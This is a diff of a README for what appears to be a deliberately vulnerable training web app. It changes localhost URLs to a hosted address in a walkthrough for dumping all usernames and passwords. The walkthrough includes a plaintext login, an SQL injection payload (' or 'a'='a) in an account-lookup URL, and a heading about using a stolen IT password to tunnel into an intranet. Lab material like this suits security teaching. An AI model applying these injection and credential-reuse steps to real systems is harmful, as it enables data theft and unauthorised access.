@@ -8,12 +8,12 @@ SELECT * FROM products WHERE name LIKE "blah";
 ```
 
 ### Steps to get all usernames and passwords
-* http://127.0.0.1:5000/
-* login: http://127.0.0.1:5000/login `hero` `8arH0SrVhZV7pApyRl` 
-* accounts: http://127.0.0.1:5000/account
-* search for `hero` and you get your own details: http://127.0.0.1:5000/account?username=hero
-* search for `bigboss` and you get an error: http://127.0.0.1:5000/account?username=bigboss
-* search for `' or 'a'='a` and you get everything!: http://127.0.0.1:5000/account?username=%27+or+%27a%27%3D%27a
+* http://phonypictures.herokuapp.com/
+* login: http://phonypictures.herokuapp.com/login `hero` `8arH0SrVhZV7pApyRl` 
+* accounts: http://phonypictures.herokuapp.com/account
+* search for `hero` and you get your own details: http://phonypictures.herokuapp.com/account?username=hero
+* search for `bigboss` and you get an error: http://phonypictures.herokuapp.com/account?username=bigboss
+* search for `' or 'a'='a` and you get everything!: http://phonypictures.herokuapp.com/account?username=%27+or+%27a%27%3D%27a
 
 ## SSH Tunnel into the private intranet
 Use the IT guy's password to do an SSL tunnel into the company intranet. 
